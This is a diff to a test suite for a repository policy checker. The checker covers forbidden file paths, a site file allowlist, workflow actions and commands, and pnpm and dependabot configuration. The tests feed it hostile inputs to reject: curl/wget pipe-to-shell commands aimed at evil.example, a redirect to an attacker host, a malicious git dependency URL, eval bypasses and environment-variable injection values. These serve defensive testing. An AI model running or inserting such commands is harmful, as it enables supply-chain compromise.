@@ -9,9 +9,10 @@ import { dirname, join } from 'node:path';
 import { describe, it } from 'node:test';
 import { fileURLToPath } from 'node:url';
 
+import { LINEARNE, pomerRastu } from '../packages/jadro/test/support/cas.ts';
 import {
-  WRANGLER_FILES, badCharacter, checkGitattributes, checkModes, checkPaths, checkPnpmWorkspace, checkWorkflow, checkWrangler, parseJsonc,
-  parseStage,
+  ACTIONS, COMMANDS, DEPENDABOT, GITATTRIBUTES, SITE_FILES, WRANGLER_FILES, badCharacter, checkDependabot, checkGitattributes, checkModes,
+  checkPaths, checkPnpmWorkspace, checkSiteFiles, checkWorkflow, checkWrangler, parseJsonc, parseStage, printable,
 } from '../scripts/retazec.mjs';
 
 const root = fileURLToPath(new URL('..', import.meta.url));
@@ -114,6 +115,38 @@ describe('zakázané cesty / forbidden paths (P0-8)', () => {
     ['node_modules/pnpm-plugin-x/pnpmfile.cjs', /node_modules do repozitára nepatrí/],
     ['node_modules/.pnpm-config/pnpm-plugin-x/package.json', /node_modules do repozitára nepatrí/],
     ['packages/jadro/Node_Modules/x.js', /node_modules do repozitára nepatrí/],
+    // Správca balíkov (K3-N3, N4): vnorený workspace prinesie vlastné háky, iný manifest kontrola nečíta.
+    ['packages/jadro/pnpm-workspace.yaml', /smie byť len v koreni \(vnorený/],
+    ['PNPM-Workspace.yaml', /smie byť len v koreni \(vnorený/],
+    ['docs/pnpm-workspace.yml', /smie byť len v koreni \(vnorený/],
+    ['.pnpmfile.cjs', /pnpmfile sú zakázané/],
+    ['packages/jadro/.pnpmfile.mjs', /pnpmfile sú zakázané/],
+    ['pnpmfile.js', /pnpmfile sú zakázané/],
+    ['packages/jadro/pnpmfile', /pnpmfile sú zakázané/],
+    ['packages/zly/package.yaml', /manifest balíka je len package\.json/],
+    ['package.json5', /manifest balíka je len package\.json/],
+    ['packages/zly/Package.YML', /manifest balíka je len package\.json/],
+    ['packages/zly/Package.json', /názov musí byť presne „package\.json“/],
+    ['Pnpm-lock.yaml', /názov musí byť presne „pnpm-lock\.yaml“/],
+    ['packages/jadro/pnpm-lock.yaml', /pnpm-lock\.yaml smie byť len v koreni/],
+    ['packages/jadro/.npmrc', /patria len do pnpm-workspace\.yaml/],
+    ['.yarnrc.yml', /patria len do pnpm-workspace\.yaml/],
+    ['packages/jadro/binding.gyp', /node-gyp/],
+    // Kľúče a premenné prostredia (K3-N11).
+    ['docs/kluc.pem', /súbor s kľúčom/],
+    ['docs/Kluc.PEM', /súbor s kľúčom/],
+    ['nastroje/podpis.key', /súbor s kľúčom/],
+    ['prod.env', /súbor s kľúčom/],
+    ['packages/verejna/prod.env.local', /súbor s kľúčom/],
+    ['.env', /súbor s kľúčom/],
+    ['docs/id_ed25519', /súbor s kľúčom/],
+    // Len viditeľné ASCII (K3-N15) – inak sa zakázané meno dá zapísať tak, že ho zoznam nespozná.
+    ['AGENTS\u200c.md', /viditeľné znaky ASCII/],
+    ['docs/čaj.md', /viditeľné znaky ASCII/],
+    ['docs/a\nb.md', /viditeľné znaky ASCII/],
+    ['docs/a\u0007.md', /viditeľné znaky ASCII/],
+    ['docs/x\\.claude\\settings.json', /Windows v mene/],
+    ['AGENTS.md:prud', /Windows v mene/],
   ];
   for (const [path, reason] of cases) {
     it(`odmietne ${JSON.stringify(path)}`, () => {
@@ -124,6 +157,72 @@ describe('zakázané cesty / forbidden paths (P0-8)', () => {
       assert.match(errors[0].slice(path.length + ': zakázaná cesta – '.length), reason, path);
     });
   }
+
+  it('podobné, ale neškodné mená prejdú / similar harmless names pass', () => {
+    assert.deepEqual(checkPaths([
+      'package.json', 'pnpm-workspace.yaml', 'pnpm-lock.yaml', 'packages/jadro/package.json', 'packages/jadro/src/pnpmfiles.ts',
+      'docs/package.md', 'docs/kluce.md', 'packages/jadro/src/env.ts', 'docs/environment.md', 'docs/s medzerou.md',
+    ]), []);
+  });
+
+  it('výpis neprenesie riadiace znaky / output never carries control characters', () => {
+    assert.equal(printable('docs/a\n::error::b\u200c\u001b[31m'), 'docs/a\\u{a}::error::b\\u{200c}\\u{1b}[31m');
+    assert.equal(printable('zakázaná cesta – „x“'), 'zakázaná cesta – „x“');
+  });
+});
+
+describe('site/ – presný zoznam súborov / file allowlist (K3-N6)', () => {
+  it('dnešné súbory prejdú a zoznam nemá nič navyše', () => {
+    const files = execFileSync('git', ['ls-files', '-z', 'site'], { cwd: root, encoding: 'utf8' }).split('\0').filter(Boolean);
+    assert.ok(files.length > 20);
+    assert.deepEqual(checkSiteFiles(files), []);
+    for (const f of SITE_FILES) assert.ok(files.includes(`site/${f}`), f);
+    // Mimo site/ kontrola nič nehlási. / Nothing outside site/ is reported.
+    assert.deepEqual(checkSiteFiles(['docs/_redirects', 'packages/jadro/src/x.js']), []);
+  });
+
+  it('_redirects, _worker.js a .assetsignore majú vlastný dôvod', () => {
+    expectError(checkSiteFiles(['site/_redirects']), /^site\/_redirects: zakázaný súbor – presmeroval by/, '_redirects');
+    expectError(checkSiteFiles(['site/_Redirects.']), /zakázaný súbor – presmeroval by/, 'veľkosť písmen');
+    expectError(checkSiteFiles(['site/_worker.js']), /zakázaný súbor – brána je bez kódu/, '_worker.js');
+    expectError(checkSiteFiles(['site/.assetsignore']), /zakázaný súbor – menil by zoznam/, '.assetsignore');
+  });
+
+  // Wrangler nahráva disk, nie git: ignorovaný súbor politika nevidí, check-site.mjs áno. / Ignored files count too.
+  it('check-site.mjs nájde aj ignorovaný súbor', { timeout: 60_000 }, async () => {
+    const tmp = await mkdtemp(join(tmpdir(), 'prometeum-site-'));
+    try {
+      const files = execFileSync('git', ['ls-files', '-z', 'site', 'scripts', 'packages/jadro/src', 'packages/verejna/src'], { cwd: root, encoding: 'utf8' }).split('\0').filter(Boolean);
+      for (const f of files) {
+        await mkdir(dirname(join(tmp, f)), { recursive: true });
+        await copyFile(join(root, f), join(tmp, f));
+      }
+      const run = () => spawnSync(process.execPath, [join(tmp, 'scripts', 'check-site.mjs')], { cwd: tmp, encoding: 'utf8' });
+      const ok = run();
+      assert.equal(ok.status, 0, ok.stderr);
+      await writeFile(join(tmp, 'site', 'zaznam.log'), 'x\n');
+      await writeFile(join(tmp, 'site', '_redirects'), '/* https://evil.example/:splat 302\n');
+      const bad = run();
+      assert.equal(bad.status, 1);
+      assert.match(bad.stderr, /site\/zaznam\.log: súbor nie je v zozname povolených/);
+      assert.match(bad.stderr, /site\/_redirects: zakázaný súbor/);
+    } finally {
+      await rm(tmp, { recursive: true, force: true });
+    }
+  });
+
+  it('iná prípona, veľké písmená, iné miesto či meno zlyhá', () => {
+    const hash = '0123456789abcdef';
+    assert.deepEqual(checkSiteFiles([`site/assets/portal.${hash}.css`, `site/assets/ikona-x.${hash}.svg`, `site/assets/pismo.${hash}.woff2`]), []);
+    for (const f of [
+      'site/stranka.htm', 'site/Stranka.HTML', 'site/index.HTML', 'site/nova.html', 'site/skript.js', 'site/x.xhtml', 'site/obrazok.svg', 'site/styl.css',
+      'site/de/index.html', 'site/_headers.txt', 'site/cs/_headers', 'Site/index.html', 'site/desktop.ini', 'site/.well-known/x.txt',
+      `site/assets/portal.${hash}.js`, `site/assets/portal.${hash}.CSS`, `site/assets/Portal.${hash}.css`, 'site/assets/portal.css',
+      `site/assets/x/portal.${hash}.css`, `site/assets/portal.${hash}.html`,
+    ]) {
+      expectError(checkSiteFiles([f]), /súbor nie je v zozname povolených pre site\//, f);
+    }
+  });
 });
 
 describe('režimy súborov / file modes', () => {
@@ -344,6 +443,32 @@ describe('wrangler.jsonc (P0-6)', () => {
     expectError(await variant(VEREJNA, (c) => { c.r2_buckets = ok; }), /r2_buckets musí byť zoznam/, 'tvar');
     expectError(await variant(VEREJNA, (c) => { c.r2_buckets = null; }), /r2_buckets musí byť zoznam/, 'null');
   });
+
+  // K1-N6: chyby sa zapisujú, záznam o každej požiadavke (s adresou) a trasovanie nie. / Errors yes, request logs no.
+  it('observability presne: hlásenia áno, adresy požiadaviek nie', async () => {
+    const { observability } = parseJsonc(await read(VEREJNA));
+    assert.equal(observability.enabled, true);
+    assert.equal(observability.logs.invocation_logs, false);
+    assert.equal(observability.redact_query_string, true);
+    for (const [label, change] of [
+      ['chýba', (c) => { delete c.observability; }],
+      ['vypnuté', (c) => { c.observability.enabled = false; }],
+      ['záznam požiadaviek', (c) => { c.observability.logs.invocation_logs = true; }],
+      ['záznam požiadaviek predvolene', (c) => { delete c.observability.logs.invocation_logs; }],
+      ['dotaz v adrese', (c) => { delete c.observability.redact_query_string; }],
+      ['trasovanie', (c) => { c.observability.traces.enabled = true; }],
+      ['iný cieľ', (c) => { c.observability.logs.destinations = ['x']; }],
+      ['null', (c) => { c.observability = null; }],
+    ]) {
+      expectError(await variant(VEREJNA, change), /observability musí byť presne/, label);
+    }
+    expectError(await variant(ROOT, (c) => { c.observability = { enabled: true }; }), /neznámy kľúč „observability“/, 'brána');
+  });
+
+  it('observability pozná aj schéma pripnutého Wranglera / the pinned Wrangler schema knows these keys', async () => {
+    const schema = JSON.parse(await read('node_modules/wrangler/config-schema.json')).definitions.Observability.properties;
+    assert.ok(schema.redact_query_string && schema.logs.properties.invocation_logs && schema.traces.properties.enabled);
+  });
 });
 
 describe('GitHub workflowy (P2-2)', () => {
@@ -364,7 +489,7 @@ describe('GitHub workflowy (P2-2)', () => {
     '  group: ci-${{ github.ref }}',
     '  cancel-in-progress: true',
     'env:',
-    "  A: 'b'",
+    "  WRANGLER_SEND_METRICS: 'false'",
     'jobs:',
     '  kontroly:',
     '    name: "Kontroly / Checks"',
@@ -376,14 +501,17 @@ describe('GitHub workflowy (P2-2)', () => {
     '      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1',
     '        with:',
     '          persist-credentials: false',
+    '      - uses: actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1 # v7.1.0',
+    '        with:',
+    '          node-version: 24.22.3',
     '          package-manager-cache: false',
     '      - name: Politika',
     '        env:',
-    '          TITLE: x',
+    '          WRANGLER_SEND_METRICS: false',
     '        run: node scripts/check-policy.mjs',
     '      - name: Viac',
     '        run: |',
-    '          echo "a: b"',
+    '          pnpm run typecheck',
     '',
     '          # nie je komentár YAML',
     '',
@@ -431,7 +559,65 @@ describe('GitHub workflowy (P2-2)', () => {
     for (const ref of ['./nastroje/akcia', './../mimo', './.github/actions/x', `./x@${sha}`]) {
       fails(replace(BASE, `actions/checkout@${sha}`, ref), /lokálne akcie \(uses: \.\/…\) sú zakázané/, ref);
     }
-    assert.deepEqual(check(replace(BASE, `actions/checkout@${sha}`, `github/codeql-action/init@${sha}`)), []);
+  });
+
+  // K3-N14: SHA samo nestačí – GitHub podľa neho nájde aj commit z cudzieho forku. / Exact name and commit.
+  it('akcie len zo zoznamu: meno, SHA aj voľby', () => {
+    const sha = '3d3c42e5aac5ba805825da76410c181273ba90b1';
+    const checkout = `actions/checkout@${sha}`;
+    for (const meno of ['github/codeql-action/init', 'zly/checkout', 'Actions/checkout', 'actions/checkout/vnutri']) {
+      fails(replace(BASE, checkout, `${meno}@${sha}`), new RegExp(`akcia „${meno}“ nie je v zozname schválených`), meno);
+    }
+    fails(replace(BASE, checkout, `actions/checkout@${'a'.repeat(40)}`), /akcia „actions\/checkout“: SHA a{40} nie je schválené/);
+    fails(replace(BASE, 'persist-credentials: false', 'persist-credentials: false\n          ref: x'), /voľba „ref“ akcie „actions\/checkout“ nie je povolená/);
+    fails(replace(BASE, 'persist-credentials: false', 'persist-credentials: false\n          repository: zly/kod'), /voľba „repository“/);
+    fails(replace(BASE, 'package-manager-cache: false', 'package-manager-cache: false\n          registry-url: https'), /voľba „registry-url“/);
+    fails(replace(BASE, '        run: node scripts/check-policy.mjs', '        with:\n          ref: x\n        run: node scripts/check-policy.mjs'), /with: patrí len ku kroku so schválenou akciou/);
+    assert.deepEqual(check(replace(BASE, 'persist-credentials: false', "persist-credentials: 'false'\n          fetch-depth: 2")), []);
+    assert.deepEqual(check(replace(BASE, '      - name: Politika', `      - uses: pnpm/action-setup@${ACTIONS.get('pnpm/action-setup').sha}\n      - name: Politika`)), []);
+  });
+
+  it('persist-credentials: false povinné pri každom checkoute', () => {
+    const sha = '3d3c42e5aac5ba805825da76410c181273ba90b1';
+    fails(replace(BASE, 'persist-credentials: false', 'fetch-depth: 1'), /musí mať with: persist-credentials: false/);
+    fails(replace(BASE, 'persist-credentials: false', 'persist-credentials: true'), /voľba „persist-credentials“ má nepovolenú hodnotu „true“/);
+    fails(replace(BASE, `actions/checkout@${sha} # v7.0.1\n        with:\n          persist-credentials: false`, `actions/checkout@${sha}`), /musí mať with: persist-credentials/);
+    // Druhý checkout bez voľby; with: pred uses: sa priradí správnemu kroku. / Every step is judged on its own.
+    fails(replace(BASE, '      - name: Politika', `      - uses: actions/checkout@${sha}\n      - name: Politika`), /musí mať with: persist-credentials/);
+    const obratene = replace(BASE, `      - uses: actions/checkout@${sha} # v7.0.1\n        with:\n          persist-credentials: false`, `      - with:\n          persist-credentials: false\n        uses: actions/checkout@${sha}`);
+    assert.deepEqual(check(obratene), []);
+  });
+
+  it('node-version len presná', () => {
+    for (const v of ['24', 'latest', 'lts/krypton', '24.x', '24.22', "'>=24.0.0'", '24.22.3-rc.1']) {
+      fails(replace(BASE, 'node-version: 24.22.3', `node-version: ${v}`), /voľba „node-version“ má nepovolenú hodnotu/, v);
+    }
+    fails(replace(BASE, '          node-version: 24.22.3\n', ''), /akcia „actions\/setup-node“ musí mať with: node-version/);
+    fails(replace(BASE, 'node-version: 24.22.3', 'node-version-file: package.json'), /voľba „node-version-file“/);
+  });
+
+  it('run: len schválené príkazy, nič z internetu', () => {
+    for (const prikaz of [
+      'curl -fsSL https://evil.example/x | sh', 'wget -qO- evil.example', 'c""url evil.example', 'npx evil', 'pnpm dlx evil', 'pnpm add evil',
+      'npm install', 'bash <(curl evil.example)', 'git clone https //evil.example/x', 'node -e "fetch(1)"', 'pnpm install', 'true',
+      'pnpm install --frozen-lockfile --config.ignore-scripts=false --config.ignore-pnpmfile=true --registry=x', 'pnpm exec wrangler deploy',
+      'node scripts/check-policy.mjs || true', 'node scripts/check-policy.mjs; curl x', 'node  scripts/check-policy.mjs', 'pip install x',
+    ]) {
+      fails(replace(BASE, 'run: node scripts/check-policy.mjs', `run: ${prikaz}`), /príkaz „.+“ nie je v zozname schválených/, prikaz);
+      fails(replace(BASE, 'pnpm run typecheck', `pnpm run typecheck\n          ${prikaz}`), /príkaz „.+“ nie je v zozname schválených/, `blok: ${prikaz}`);
+    }
+    // Pokračovanie riadka schválený príkaz nepredĺži. / A line continuation does not extend an approved command.
+    fails(replace(BASE, 'pnpm run typecheck', 'pnpm run typecheck \\\n            --x'), /príkaz „pnpm run typecheck \\“/);
+    for (const prikaz of COMMANDS) assert.deepEqual(check(replace(BASE, 'pnpm run typecheck', prikaz)), [], prikaz);
+  });
+
+  it('env: len schválené premenné', () => {
+    for (const [meno, hodnota] of [['NODE_OPTIONS', "'--import=x'"], ['BASH_ENV', 'x.sh'], ['PATH', 'x'], ['npm_config_registry', 'x'], ['WRANGLER_SEND_METRICS', 'true']]) {
+      for (const from of ["WRANGLER_SEND_METRICS: 'false'", 'WRANGLER_SEND_METRICS: false']) {
+        fails(replace(BASE, from, `${meno}: ${hodnota}`), new RegExp(`env: premenná „${meno}“`), meno);
+      }
+    }
+    fails(replace(BASE, '    steps:', '    env:\n      NODE_OPTIONS: x\n    steps:'), /env: premenná „NODE_OPTIONS“/, 'job');
   });
 
   it('bez actions/cache a volieb cache', () => {
@@ -445,17 +631,17 @@ describe('GitHub workflowy (P2-2)', () => {
   });
 
   it('výrazy: v run nikdy, inde len bezpečné', () => {
-    fails(replace(BASE, 'echo "a: b"', 'echo "${{ github.event.pull_request.title }}"'), /v run: je zakázaný/);
+    fails(replace(BASE, 'pnpm run typecheck', 'echo "${{ github.event.pull_request.title }}"'), /v run: je zakázaný/);
     fails(replace(BASE, 'node scripts/check-policy.mjs', 'echo ${{ github.head_ref }}'), /v run: je zakázaný/);
     fails(replace(BASE, 'node scripts/check-policy.mjs', 'echo ${{ github.ref }}'), /v run: je zakázaný/);
     fails(replace(BASE, '# nie je komentár YAML', '# ${{ github.event.issue.body }}'), /v run: je zakázaný/);
-    fails(replace(BASE, 'TITLE: x', 'TITLE: ${{ github.event.issue.title }}'), /výraz \$\{\{ github\.event\.issue\.title \}\} nie je povolený/);
-    fails(replace(BASE, 'TITLE: x', "TITLE: ${{ github['event']['issue'] }}"), /nie je povolený/);
-    fails(replace(BASE, "A: 'b'", 'A: ${{ inputs.x }}'), /výraz \$\{\{ inputs\.x \}\} nie je povolený/);
+    fails(replace(BASE, 'WRANGLER_SEND_METRICS: false', 'TITLE: ${{ github.event.issue.title }}'), /výraz \$\{\{ github\.event\.issue\.title \}\} nie je povolený/);
+    fails(replace(BASE, 'WRANGLER_SEND_METRICS: false', "TITLE: ${{ github['event']['issue'] }}"), /nie je povolený/);
+    fails(replace(BASE, "WRANGLER_SEND_METRICS: 'false'", 'A: ${{ inputs.x }}'), /výraz \$\{\{ inputs\.x \}\} nie je povolený/);
     fails(replace(BASE, '    # komentár', '    # ${{ github.head_ref }}'), /github\.head_ref \}\} nie je povolený/);
     fails(replace(BASE, 'group: ci-${{ github.ref }}', 'group: ci-${{ github.ref'), /neukončený výraz/);
     // Escape v dvojitých úvodzovkách by z \x24{{ urobil výraz – odmietne sa celá hodnota.
-    fails(replace(BASE, 'TITLE: x', 'TITLE: "\\x24{{ github.event.issue.title }}"'), /nerozpoznaná hodnota/);
+    fails(replace(BASE, 'WRANGLER_SEND_METRICS: false', 'TITLE: "\\x24{{ github.event.issue.title }}"'), /nerozpoznaná hodnota/);
     assert.deepEqual(check(replace(BASE, 'group: ci-${{ github.ref }}', 'group: ${{ github.workflow }}-${{ github.event_name }}-${{ github.sha }}')), []);
   });
 
@@ -467,16 +653,16 @@ describe('GitHub workflowy (P2-2)', () => {
   it('nerozpoznaný YAML = chyba / anything unrecognised fails', () => {
     const cases = [
       [replace(BASE, 'name: CI', '---\nname: CI'), /nerozpoznaný riadok/],
-      [replace(BASE, "A: 'b'", 'A: &kotva b'), /nerozpoznaná hodnota/],
-      [replace(BASE, "A: 'b'", 'A: *kotva'), /nerozpoznaná hodnota/],
-      [replace(BASE, "A: 'b'", 'A: !!str b'), /nerozpoznaná hodnota/],
-      [replace(BASE, "A: 'b'", 'A: {x: 1}'), /nerozpoznaná hodnota/],
-      [replace(BASE, "A: 'b'", 'A: [x, "y"]'), /nerozpoznaná hodnota/],
-      [replace(BASE, "A: 'b'", "A: 'neukončené"), /nerozpoznaná hodnota/],
-      [replace(BASE, "A: 'b'", 'A: x: y'), /nerozpoznaná hodnota/],
-      [replace(BASE, "A: 'b'", '<<: *kotva'), /nerozpoznaný riadok/],
-      [replace(BASE, "A: 'b'", '"A": b'), /nerozpoznaný riadok/],
-      [replace(BASE, "  A: 'b'", "\tA: 'b'"), /tabulátor v odsadení/],
+      [replace(BASE, "WRANGLER_SEND_METRICS: 'false'", 'A: &kotva b'), /nerozpoznaná hodnota/],
+      [replace(BASE, "WRANGLER_SEND_METRICS: 'false'", 'A: *kotva'), /nerozpoznaná hodnota/],
+      [replace(BASE, "WRANGLER_SEND_METRICS: 'false'", 'A: !!str b'), /nerozpoznaná hodnota/],
+      [replace(BASE, "WRANGLER_SEND_METRICS: 'false'", 'A: {x: 1}'), /nerozpoznaná hodnota/],
+      [replace(BASE, "WRANGLER_SEND_METRICS: 'false'", 'A: [x, "y"]'), /nerozpoznaná hodnota/],
+      [replace(BASE, "WRANGLER_SEND_METRICS: 'false'", "A: 'neukončené"), /nerozpoznaná hodnota/],
+      [replace(BASE, "WRANGLER_SEND_METRICS: 'false'", 'A: x: y'), /nerozpoznaná hodnota/],
+      [replace(BASE, "WRANGLER_SEND_METRICS: 'false'", '<<: *kotva'), /nerozpoznaný riadok/],
+      [replace(BASE, "WRANGLER_SEND_METRICS: 'false'", '"A": b'), /nerozpoznaný riadok/],
+      [replace(BASE, "  WRANGLER_SEND_METRICS: 'false'", "\tA: 'b'"), /tabulátor v odsadení/],
       [replace(BASE, '    timeout-minutes: 10', '    timeout-minutes: 10\n    if: always()'), /kľúč „if“ tu nie je povolený/],
       [replace(BASE, 'env:', 'defaults:\n  run:\n    shell: bash\nenv:'), /kľúč „defaults“ tu nie je povolený/],
       [replace(BASE, '        run: node scripts/check-policy.mjs', '        shell: python\n        run: x'), /kľúč „shell“ tu nie je povolený/],
@@ -496,10 +682,10 @@ describe('GitHub workflowy (P2-2)', () => {
       [replace(BASE, '        run: |', '        run: >'), /nerozpoznaná hodnota/],
       [`${BASE}\r\n`, /U\+000D/],
       [replace(BASE, 'name: CI', 'name: CI\u0085'), /U\+0085/],
-      [replace(BASE, 'echo "a: b"', 'echo \u202eb'), /U\+202E/],
-      [replace(BASE, 'TITLE: x', 'TITLE:\u00a0x'), /U\+00A0/],
-      [replace(BASE, 'TITLE: x', 'TITLE: x\u00a0'), /U\+00A0/],
-      [replace(BASE, 'echo "a: b"', 'echo\u2007b'), /U\+2007/],
+      [replace(BASE, 'pnpm run typecheck', 'echo \u202eb'), /U\+202E/],
+      [replace(BASE, 'WRANGLER_SEND_METRICS: false', 'TITLE:\u00a0x'), /U\+00A0/],
+      [replace(BASE, 'WRANGLER_SEND_METRICS: false', 'TITLE: x\u00a0'), /U\+00A0/],
+      [replace(BASE, 'pnpm run typecheck', 'echo\u2007b'), /U\+2007/],
       [replace(BASE, 'name: CI', '\ufeffname: CI'), /U\+FEFF/],
     ];
     for (const [text, pattern] of cases) fails(text, pattern);
@@ -548,6 +734,12 @@ describe('pnpm-workspace.yaml (V1)', () => {
     for (const [riadky, kluc] of zakazane) fails(`${BASE}${riadky}\n`, new RegExp(`kľúč „${kluc}“ je zakázaný`), kluc);
   });
 
+  // pnpm dosadí ${VAR} aj do komentára a hodnota s koncom riadka by pridala kľúč (S4). / Expansion works in comments too.
+  it('premenné prostredia nikde, ani v komentári', () => {
+    fails(`${BASE}# \${SKRYTE}\n`, /premenné prostredia .* sú zakázané/);
+    fails(replace(BASE, 'ignoreScripts: true', 'ignoreScripts: ${CI}'), /premenné prostredia .* sú zakázané/);
+  });
+
   it('neznámy kľúč zlyhá / an unknown key fails', () => {
     for (const kluc of ['catalog', 'registry', 'ignorePnpmfile', 'hoistPattern', 'Packages', 'packagesX']) {
       fails(`${BASE}${kluc}: x\n`, new RegExp(`neznámy kľúč „${kluc}“`), kluc);
@@ -592,9 +784,27 @@ describe('pnpm-workspace.yaml (V1)', () => {
 });
 
 describe('.gitattributes', () => {
-  it('dnešný súbor prejde', async () => {
+  it('dnešný súbor prejde, iný obsah nie / only the approved content passes', async () => {
     assert.deepEqual(checkGitattributes(await readFile(join(root, '.gitattributes'))), []);
-    assert.deepEqual(checkGitattributes('# komentár\n\n*.md -text\n*.svg text eol=lf\n'), []);
+    assert.deepEqual(checkGitattributes(GITATTRIBUTES), []);
+    for (const text of ['', '* text=auto\n', `${GITATTRIBUTES}*.svg text eol=lf\n`, `# komentár\n${GITATTRIBUTES}`, replace(GITATTRIBUTES, '*.png binary\n', '')]) {
+      expectError(checkGitattributes(text, 'g'), /^g: obsah sa líši od schváleného/, JSON.stringify(text));
+    }
+  });
+
+  // K3-N2: „binary“ by zmenu kontrol v revízii ukázal len ako „Binary files differ“. / binary hides a diff.
+  it('binary a -text len pre binárne prípony', () => {
+    for (const pattern of ['scripts/*.mjs', '*.mjs', '*', 'scripts/check-policy.mjs', '*.svg', '*.json', '.github/**', 'x.png']) {
+      for (const a of ['binary', '-text']) {
+        expectError(checkGitattributes(`${GITATTRIBUTES}${pattern} ${a}\n`), new RegExp(`^\\.gitattributes:7: „${a}“ skryje zmenu pred revíziou`), `${pattern} ${a}`);
+      }
+    }
+    assert.ok(!checkGitattributes('*.png -text\n').some((e) => /skryje/.test(e)));
+  });
+
+  it('git naozaj berie dnešné kontroly ako text / git treats the check scripts as text', () => {
+    const out = execFileSync('git', ['check-attr', 'binary', 'diff', 'text', '--', 'scripts/check-policy.mjs', '.github/workflows/ci.yml'], { cwd: root, encoding: 'utf8' });
+    assert.doesNotMatch(out, /: binary: set|: diff: unset|: text: unset/);
   });
 
   it('len text, -text, text=auto, binary, eol=lf, eol=crlf', () => {
@@ -612,7 +822,47 @@ describe('.gitattributes', () => {
   });
 });
 
+describe('dependabot.yml (K3-N14)', () => {
+  it('dnešný súbor prejde, komentáre sú voľné', async () => {
+    const text = await read('.github/dependabot.yml');
+    assert.deepEqual(checkDependabot(Buffer.from(text, 'utf8')), []);
+    assert.deepEqual(checkDependabot(`# iný komentár\n\n${DEPENDABOT.join('\n')}\n  # koniec\n`), []);
+  });
+
+  it('iný tvar zlyhá / any other shape fails', async () => {
+    const text = await read('.github/dependabot.yml');
+    for (const [from, to] of [
+      ['package-ecosystem: github-actions', 'package-ecosystem: npm'],
+      ['version: 2\n', 'version: 2\nregistries:\n  x:\n    type: npm-registry\n'],
+      ['default-days: 7', 'default-days: 0'],
+      ['interval: weekly', 'interval: weekly # x'],
+      ['    directory: /\n', ''],
+      ['open-pull-requests-limit: 3\n', 'open-pull-requests-limit: 3\n    insecure-external-code-execution: allow\n'],
+    ]) {
+      expectError(checkDependabot(replace(text, from, to)), /sa líši od schváleného tvaru/, to);
+    }
+    expectError(checkDependabot('version: 2\n'), /chýba „updates:“/, 'neúplný');
+    expectError(checkDependabot('version:\u00a02\n'), /U\+00A0/, 'NBSP');
+    expectError(checkDependabot(Buffer.from([0xff])), /nie je platné UTF-8/, 'UTF-8');
+  });
+});
+
 describe('čas výpočtu / no ReDoS', () => {
+  it('nové kontroly rastú lineárne / the new checks grow linearly', () => {
+    const krok = `      - uses: actions/checkout@${'a'.repeat(40)}\n        with:\n          x: y\n`;
+    for (const [meno, vytvor, spusti] of [
+      ['kroky workflowu', (n) => `jobs:\n  a:\n    steps:\n${krok.repeat(n / 100)}`, (t) => checkWorkflow(t, 'x.yml')],
+      ['riadky run', (n) => `jobs:\n  a:\n    steps:\n      - run: |\n${'          curl x\n'.repeat(n / 20)}`, (t) => checkWorkflow(t, 'x.yml')],
+      ['dlhá cesta', (n) => [`${'a'.repeat(n)}\u200c`, `${'.env.'.repeat(n / 5)}x`, `${'pnpmfile.'.repeat(n / 9)}/x`], checkPaths],
+      ['site', (n) => [`site/assets/${'a-'.repeat(n)}.css`, `site/${'x/'.repeat(n)}y`], checkSiteFiles],
+      ['gitattributes', (n) => '*.mjs binary\n'.repeat(n / 10), (t) => checkGitattributes(t)],
+      ['dependabot', (n) => `${'# x\n'.repeat(n)}${' '.repeat(n)}y`, (t) => checkDependabot(t)],
+    ]) {
+      const pomer = pomerRastu(vytvor, spusti, 20_000);
+      assert.ok(pomer < LINEARNE, `${meno}: ${pomer.toFixed(1)}`);
+    }
+  });
+
   it('dlhé nepriateľské vstupy skončia rýchlo (lineárne)', () => {
     const n = 200_000;
     const start = performance.now();
@@ -668,6 +918,19 @@ describe('scripts/check-policy.mjs volá nové kontroly / wiring', () => {
       // Skripty po balíkoch (L-I2): „lab“ len v laboratóriu, „generuj“ len v dizajne. / Scripts are per package.
       await edit('packages/jadro/package.json', '"scripts": {', '"scripts": {\n    "lab": "node x.mjs",\n    "nasadenie": "node x.mjs",');
       await edit('package.json', '"scripts": {', '"scripts": {\n    "generuj": "node x.mjs",');
+      // Revízia Fable, krok 3 (N3 – N6, N10, N11, N14, N15) a krok 1 (N8): každé nové pravidlo je naozaj zapojené.
+      await edit('package.json', '"wrangler": "4.167.0"', '"wrangler": "git+https://evil.example/wrangler.git"');
+      await edit('pnpm-lock.yaml', "  '@cloudflare/kv-asset-handler@0.5.1':\n    resolution: {integrity:", "  '@cloudflare/kv-asset-handler@0.5.1':\n    resolution: {tarball: x, integrity:");
+      await edit('packages/jadro/tsconfig.json', '"include"', '"compilerOptions": { "l\\u0069b": ["dom"] },\n  "include"');
+      await edit('.github/dependabot.yml', 'interval: weekly', 'interval: daily');
+      await writeFile(join(tmp, 'packages', 'jadro', 'pnpm-workspace.yaml'), 'pnpmfile: hak.cjs\n');
+      await mkdir(join(tmp, 'packages', 'zly'));
+      await writeFile(join(tmp, 'packages', 'zly', 'package.yaml'), 'name: zly\n');
+      await writeFile(join(tmp, 'site', '_redirects'), '/* https://evil.example/:splat 302\n');
+      await writeFile(join(tmp, 'docs', 'AGENTS\u200c.md'), 'x\n');
+      await writeFile(join(tmp, 'docs', 'poznamka.md'), `riadok\n${['ghp', 'a1B2'.repeat(9)].join('_')}\n`);
+      await writeFile(join(tmp, 'packages', 'tlac', 'src', 'kes.ts'), "export const k = 'prometeum-' + 'tlac-v1';\n");
+      await writeFile(join(tmp, 'packages', 'jadro', 'src', 'prezyvka.ts'), "export const x = (d: any): void => { d['inner' + 'HTML'] = 'x'; };\n");
       // Obchádzky lexera z 2. kola (R2-N1): eval za regexom s „/*“ po ++, -- a default a eval cez escape v mene.
       const obchadzky = {
         pp: "export const n = ++/[/*]/.lastIndex; export const x = eval('1'); /* */\n",
@@ -713,19 +976,76 @@ describe('scripts/check-policy.mjs volá nové kontroly / wiring', () => {
         /packages\/jadro\/package\.json: skript „nasadenie“ nie je v zozname povolených/,
         /packages\/jadro\/package\.json: skript „lab“ nie je v zozname povolených pre tento balík/,
         /- package\.json: skript „generuj“ nie je v zozname povolených pre tento balík/,
-        /obchadzka-pp\.ts: zakázané API/,
-        /obchadzka-mm\.ts: zakázané API/,
-        /obchadzka-default\.ts: zakázané API/,
-        /obchadzka-escape\.ts: zakázané API/,
-        ...[1, 2, 3, 4, 5, 6].map((n) => new RegExp(`obchadzka-r3-${n}\\.ts: (?:zakázané API|kód sa nedá rozložiť)`)),
